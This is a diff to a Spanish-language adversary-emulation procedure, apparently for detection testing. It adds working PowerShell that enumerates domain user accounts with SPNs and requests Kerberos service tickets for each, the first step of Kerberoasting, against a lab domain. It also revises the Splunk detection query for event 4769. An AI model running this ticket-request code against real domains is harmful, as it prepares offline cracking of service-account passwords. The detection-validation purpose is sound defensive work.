@@ -16,13 +16,30 @@ risk: R3
 port: 88  # Kerberos al DC
 source: propio
 license: Propietario
-# Representativo: solicita TGS de las cuentas con SPN del dominio. El marcador
-# queda en la salida para correlacionar. No se ejecuta contra el lab todavia.
+# Representativo y BENIGNO: enumera cuentas de USUARIO con SPN y solicita su TGS
+# (lo que deja el 4769 en el DC). No vuelca ni craquea el ticket; su valor nunca
+# entra en el contexto de ningun modelo. La limpieza purga los tickets cacheados.
 command: |
   Write-Output "aidversary-run:{marker}"
-  setspn -T evilcorp -Q */*
-  # La solicitud de TGS la realiza el ejecutor del procedimiento curado;
-  # el valor del ticket nunca entra en el contexto de ningun modelo.
+  Add-Type -AssemblyName System.IdentityModel
+  $s = New-Object DirectoryServices.DirectorySearcher([ADSI]"LDAP://DC=evilcorp,DC=net")
+  $s.Filter = "(&(objectCategory=user)(servicePrincipalName=*))"
+  $s.PageSize = 200
+  [void]$s.PropertiesToLoad.Add("servicePrincipalName")
+  [void]$s.PropertiesToLoad.Add("samAccountName")
+  $n = 0
+  foreach ($r in $s.FindAll()) {
+    $spn = $r.Properties["serviceprincipalname"][0]
+    $sam = $r.Properties["samaccountname"][0]
+    if ($spn) {
+      try {
+        New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $spn | Out-Null
+        $n++
+        Write-Output "TGS solicitado para $sam ($spn)"
+      } catch { Write-Output "fallo TGS $sam : $($_.Exception.Message)" }
+    }
+  }
+  Write-Output "aidversary-kerberoast-tickets:$n"
 cleanup: |
   # Limpieza: purgar los tickets Kerberos cacheados por esta sesion.
   klist purge
@@ -38,11 +55,15 @@ telemetry:
     logsource: security
     event_id: 4769
     indicators: ["4769", "0x17"]
+    # OJO: el evento 4769 lo genera el DC y NO lleva nuestro marcador. Se
+    # correlaciona por VENTANA estrecha + la IP del host solicitante ({host_ip},
+    # que en el 4769 aparece como IpAddress, p. ej. ::ffff:192.168.1.168). Es
+    # independiente del cifrado (AES 0x12 o RC4 0x17): muchos labs ya emiten AES,
+    # asi que fijar 0x17 daria un falso negativo. La solicitud TGS RC4 anomala es
+    # senal de deteccion, pero la telemetria base es cualquier 4769 nuestro.
     native_query:
-      splunk: >-
-        search index=wineventlog host={host} EventCode=4769 Ticket_Encryption_Type=0x17
-        earliest=-30m
+      splunk: 'search index={index} EventCode=4769 "{host_ip}"'
 expected_detections:
-  - rule_name: Kerberoasting - Anomalous TGS Requests
+  - rule_name: AIDV Kerberoasting TGS Requests
     technique_id: T1558.003
-    description: Volumen anomalo de solicitudes TGS RC4 por una sola cuenta.
+    description: Solicitudes de TGS de cuentas de servicio (SPN) para roasting.
